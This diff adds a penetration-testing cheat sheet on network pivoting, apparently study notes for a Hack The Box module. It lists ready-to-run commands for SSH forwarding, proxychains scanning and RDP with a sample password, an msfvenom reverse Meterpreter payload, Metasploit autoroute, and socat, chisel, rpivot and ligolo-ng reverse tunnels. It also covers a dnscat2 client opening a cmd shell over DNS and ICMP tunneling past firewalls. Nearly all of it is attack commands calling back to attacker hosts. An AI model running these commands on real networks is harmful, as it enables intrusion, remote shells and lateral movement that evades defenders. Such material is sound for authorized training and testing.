@@ -1,0 +1,307 @@
+==================================================================
+PIVOTING, TUNNELING & PORT FORWARDING -- CHEAT SHEET
+Format: command(s) first, then a "#" line explaining what it does.
+Replace IP / PORT / DOMAIN / SUBNET placeholders with real values.
+==================================================================
+
+
+##################################################################
+# 1. RECON -- FIND OUT WHAT YOU CAN REACH
+##################################################################
+
+ifconfig
+ip route
+netstat -r
+# Lists every NIC and route on the pivot. A host with a public AND a
+# private IP (or two private IPs on different subnets) is dual-homed --
+# exactly what makes it useful as a pivot.
+
+
+##################################################################
+# 2. SSH LOCAL PORT FORWARDING (-L)
+##################################################################
+
+ssh -L 1234:localhost:3306 ubuntu@10.129.202.64
+# Maps a service that ONLY the pivot can reach (e.g. MySQL on its own
+# 127.0.0.1:3306) onto local port 1234 on your own machine.
+
+ssh -L 1234:localhost:3306 -L 8080:localhost:80 ubuntu@10.129.202.64
+# Stack multiple -L flags in one command to forward several services at once.
+
+
+##################################################################
+# 3. SSH DYNAMIC PORT FORWARDING (-D) + PROXYCHAINS
+##################################################################
+
+ssh -D 9050 ubuntu@10.129.202.64
+# Opens a local SOCKS4/5 listener on 9050 -- routes traffic to ANY
+# destination the pivot can reach, not just one fixed port.
+
+tail -4 /etc/proxychains.conf
+# meanwile
+# defaults set to "tor"
+socks4  127.0.0.1 9050
+# Points proxychains at the SOCKS port opened above.
+
+proxychains nmap -v -sn 172.16.5.1-200
+# Ping-sweeps the internal network through the tunnel.
+
+proxychains msfconsole
+# Routes an entire framework's traffic through the SOCKS tunnel.
+
+proxychains xfreerdp /v:172.16.5.19 /u:victor /p:pass@123
+# Full RDP session to an internal host, pivoted through the tunnel.
+
+
+##################################################################
+# 4. SSH REMOTE / REVERSE PORT FORWARDING (-R)
+##################################################################
+
+msfvenom -p windows/x64/meterpreter/reverse_https lhost=<InternalIPofPivotHost> -f exe -o backupscript.exe LPORT=8080
+# Payload's LHOST is the PIVOT's internal IP, NOT the attacker's --
+# the target can only route to the pivot, not to you directly.
+
+ssh -R <InternalIPofPivotHost>:8080:0.0.0.0:8000 ubuntu@<ipAddressofTarget> -vN
+# Reverse forward: the pivot listens on ITS OWN :8080 and relays
+# anything that connects there back to your attack host's :8000.
+# Start your multi/handler on 0.0.0.0:8000 BEFORE firing the payload.
+
+
+##################################################################
+# 5. METERPRETER -- AUTOROUTE, SOCKS_PROXY, PORTFWD
+##################################################################
+
+use auxiliary/server/socks_proxy
+set SRVPORT 9050
+set SRVHOST 0.0.0.0
+set version 4a
+run
+# Starts a SOCKS4a proxy backed by Metasploit itself -- pair with
+# proxychains exactly like the SSH -D method, but no SSH needed.
+
+use post/multi/manage/autoroute
+set SESSION 1
+set SUBNET 172.16.5.0
+run
+# Tells the whole Metasploit framework to route that subnet through
+# this specific session.
+
+run autoroute -s 172.16.5.0/23
+# Same thing, run directly from inside an active meterpreter session.
+
+portfwd add -l 3300 -p 3389 -r 172.16.5.19
+# Local forward inside meterpreter: local:3300 -> pivot relays -> 172.16.5.19:3389
+
+portfwd add -R -l 8081 -p 1234 -L 10.10.14.18
+# Reverse forward inside meterpreter: pivot listens on :1234, relays
+# back to your attack host's :8081 (-L is YOUR IP here).
+
+
+##################################################################
+# 6. SOCAT -- RAW REDIRECTION, NO SSH NEEDED
+##################################################################
+
+socat TCP4-LISTEN:8080,fork TCP4:MY-IP:MY-PORT
+# On the pivot: relays anything hitting its :8080 straight to another
+# IP:port -- works for both reverse shells (redirect to your listener)
+# and bind shells (redirect inbound to an internal bind port). 'fork'
+# keeps the listener alive for multiple connections.
+
+
+##################################################################
+# 7. PLINK.EXE -- SSH FROM A WINDOWS ATTACK HOST
+##################################################################
+
+plink -ssh -D 9050 ubuntu@10.129.15.50
+# Windows CLI equivalent of ssh -D. Pair with Proxifier (GUI) pointed
+# at 127.0.0.1:9050 as a SOCKS4 proxy to pivot GUI apps on Windows.
+
+
+##################################################################
+# 8. SSHUTTLE -- SSH PIVOTING WITHOUT PROXYCHAINS
+##################################################################
+
+sshuttle -r ubuntu@10.129.202.64 172.16.5.0/23 -v
+# Python tool that rewrites iptables to route an entire subnet through
+# an SSH connection automatically -- no proxychains wrapping needed.
+# SSH-only: doesn't support Tor or HTTP proxies.
+
+
+##################################################################
+# 9. RPIVOT -- REVERSE SOCKS PROXY
+##################################################################
+
+python2 server.py --proxy-port 9050 --server-port 9999 --server-ip 0.0.0.0
+# Attacker side: starts a server waiting for the pivot to connect in.
+
+scp -r rpivot ubuntu@<IpaddressOfTarget>:/home/ubuntu/
+# Copies the tool over to the pivot/victim host first.
+
+python2 client.py --server-ip MY-IP --server-port 9999
+# Pivot side: connects OUT to the attacker's server.py.
+
+proxychains firefox-esr 172.16.5.135:80
+# Browse an internal web server through the now-established tunnel.
+
+python client.py --server-ip <TargetWebServerIP> --server-port 8080 --ntlm-proxy-ip <ProxyIP> --ntlm-proxy-port 8081 --domain <WindowsDomain> --username <user> --password <pass>
+# Variant for when the only way out is through an NTLM-authenticated
+# corporate HTTP proxy.
+
+
+##################################################################
+# 10. WINDOWS NETSH -- BUILT-IN PORT FORWARDING
+##################################################################
+
+netsh.exe interface portproxy add v4tov4 listenport=8080 listenaddress=10.129.58.112 connectport=3389 connectaddress=172.16.6.50
+
+netsh.exe interface portproxy add v4tov4 listenport=8080 listenaddress=Extrnal-IP-pivot connectport=3389 connectaddress=IP-Victim
+# No extra binary needed. Redirects traffic hitting the pivot's :8080
+# to an internal victim's :3389 (or whatever port you need).
+
+netsh.exe interface portproxy show v4tov4
+# Lists currently configured portproxy rules on this host.
+# NOTE: rules persist across reboots -- clean up when done, and expect
+# defenders to be able to spot this easily with the same show command.
+
+
+##################################################################
+# 11. DNS TUNNELING WITH DNSCAT2
+##################################################################
+
+sudo ruby dnscat2.rb --dns host=10.10.14.18,port=53,domain=inlanefreight.local --no-cache
+# Starts the dnscat2 server on your attack infra, authoritative for a domain.
+
+git clone https://github.com/lukebaggett/dnscat2-powershell.git
+# Windows-side PowerShell client.
+
+Import-Module .\dnscat2.ps1
+# Imports the module on the Windows target.
+
+Start-Dnscat2 -DNSserver 10.10.14.18 -Domain inlanefreight.local -PreSharedSecret 0ec04a91cd1e963f8c03ca499d589d21 -Exec cmd
+# Connects to your dnscat2 server and opens a shell -- entire session
+# rides inside DNS TXT record queries. Slow, but almost never blocked.
+
+
+##################################################################
+# 12. CHISEL -- SOCKS5 OVER HTTP (FORWARD & REVERSE)
+##################################################################
+
+./chisel server -v -p 1234 --socks5
+# FORWARD mode: start the server ON THE PIVOT.
+
+./chisel client -v 10.129.202.64:1234 socks
+# FORWARD mode: connect to it from your attack host.
+# Add the resulting SOCKS port to proxychains.conf afterward.
+
+sudo ./chisel server --reverse -v -p 1234 --socks5
+# REVERSE mode: start the server on YOUR attack host instead --
+# use this when the pivot can't accept inbound connections at all.
+
+./chisel client -v 10.10.14.17:1234 R:socks
+# REVERSE mode: the pivot (client) connects OUTBOUND to you.
+# R: prefix tells chisel to reverse the tunnel direction.
+
+
+##################################################################
+# 13. ICMP TUNNELING WITH PTUNNEL-NG
+##################################################################
+
+sudo apt install automake autoconf -y
+cd ptunnel-ng/
+sed -i '$s/.*/LDFLAGS=-static "${NEW_WD}\/configure" --enable-static $@ \&\& make clean \&\& make -j${BUILDJOBS:-4} all/' autogen.sh
+./autogen.sh
+# Builds a STATIC binary -- avoids glibc version mismatches when you
+# transfer it to the pivot/target.
+
+sudo ./ptunnel-ng -r10.129.202.64 -R22
+# Starts the ICMP tunnel SERVER on the pivot, wrapping SSH (port 22).
+
+sudo ./ptunnel-ng -p10.129.202.64 -l2222 -r10.129.202.64 -R22
+# Starts the CLIENT on your attack host, exposing the tunnel on local :2222.
+
+ssh -p2222 -lubuntu 127.0.0.1
+# Normal SSH traffic, now entirely re-encapsulated inside ICMP echo
+# request/reply packets -- survives firewalls that only allow ping.
+
+ssh -D 9050 -p2222 -lubuntu 127.0.0.1
+# Stack dynamic forwarding ON TOP of the ICMP tunnel -- proxychains
+# traffic now rides inside ping packets too.
+
+
+##################################################################
+# 14. SOCKSOVERRDP -- SOCKS PROXY INSIDE RDP ITSELF
+##################################################################
+
+regsvr32.exe SocksOverRDP-Plugin.dll
+# Registers the Dynamic Virtual Channel (DVC) plugin on your Windows
+# attack host. Then mstsc.exe to the pivot as normal -- the plugin
+# auto-activates and exposes a SOCKS listener on 127.0.0.1:1080.
+# On the far end: run SocksOverRDP-Server.exe AS ADMIN, then point
+# Proxifier at 127.0.0.1:1080 to route any Windows GUI tool through it.
+
+
+##################################################################
+# 15. LIGOLO-NG -- MODERN ALTERNATIVE (NOT IN ORIGINAL HTB MODULE)
+##################################################################
+
+./proxy -selfcert
+# On your attack host -- starts the Ligolo-ng proxy server.
+
+./agent -connect 10.10.14.18:11601 -ignore-cert
+# On the pivot -- connects back to the proxy.
+
+# (from the proxy console)
+session
+tunnel_start
+# Selects the connected agent and starts routing.
+
+sudo ip tuntap add user $(whoami) mode tun ligolo
+sudo ip link set ligolo up
+sudo ip route add 172.16.5.0/23 dev ligolo
+# One-time local setup: creates a REAL TUN interface and routes the
+# target subnet through it. Unlike SOCKS/proxychains, this means full
+# SYN scans (-sS) work correctly -- no need for -sT.
+
+
+##################################################################
+# QUICK PICKER -- "I have X, I need Y"
+##################################################################
+
+SSH on the pivot, need ONE specific service
+  -> ssh -L  (local forward -- simplest option)
+
+SSH on the pivot, need to reach/scan a WHOLE subnet
+  -> ssh -D + proxychains, or sshuttle if you don't want to wrap every command
+
+Target has no route back to you at all
+  -> ssh -R, or Chisel/Rpivot in reverse mode if SSH isn't an option
+
+Already have a Meterpreter session, no SSH creds
+  -> run autoroute -s SUBNET  +  auxiliary/server/socks_proxy
+
+No SSH binary anywhere on the pivot
+  -> socat (pure redirector) or chisel (single static binary, no deps)
+
+Pivot's firewall blocks ALL inbound connections
+  -> chisel server --reverse  or  rpivot  -- pivot calls OUT to you instead
+
+Only ICMP (ping) survives the firewall
+  -> ptunnel-ng -- wraps SSH inside ICMP echo request/reply
+
+Only DNS resolution survives the firewall
+  -> dnscat2 -- even slower than ICMP, but almost never fully blocked
+
+Windows-only network, no SSH client or server anywhere
+  -> Plink.exe + Proxifier (if an SSH server exists somewhere)
+     or SocksOverRDP (works over pure RDP, no SSH needed at all)
+
+Need full SYN scans (-sS) to work THROUGH the tunnel
+  -> Ligolo-ng (real TUN interface) or sshuttle -- proxychains/SOCKS
+     tunnels only support full TCP-connect scans (-sT)
+
+Only built-in Windows tools allowed, nothing new installed
+  -> netsh interface portproxy -- but also the easiest for defenders to spot
+
+==================================================================
+END OF CHEAT SHEET
+==================================================================
